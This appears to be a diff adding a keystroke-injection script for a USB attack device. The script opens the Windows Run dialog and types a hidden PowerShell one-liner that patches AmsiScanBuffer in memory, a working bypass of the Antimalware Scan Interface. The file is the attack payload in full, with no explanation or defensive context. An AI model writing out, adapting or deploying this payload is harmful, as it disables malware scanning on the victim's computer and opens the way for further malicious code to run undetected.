@@ -1,0 +1,13 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "$k=Add-Type -MemberDefinition
+STRING  '[DllImport("kernel32")]public static extern IntPtr GetProcAddress(IntPtr h,string
+STRING  p);[DllImport("kernel32")]public static extern IntPtr LoadLibrary(string
+STRING  n);[DllImport("kernel32")]public static extern bool VirtualProtect(IntPtr a,uint s,uint n,out
+STRING  uint o);' -Name A2 -Namespace B
+STRING  -PassThru;$h=[B.A2]::LoadLibrary('amsi.dll');$a=[B.A2]::GetProcAddress($h,'AmsiScanBuffer');$o
+STRING =0;[B.A2]::VirtualProtect($a,5,0x40,[ref]$o)|Out-Null;$p=[byte[]](0xB8,0x57,0x00,0x07,0x80,0xC3
+STRING );[Runtime.InteropServices.Marshal]::Copy($p,0,$a,6)"
+ENTER
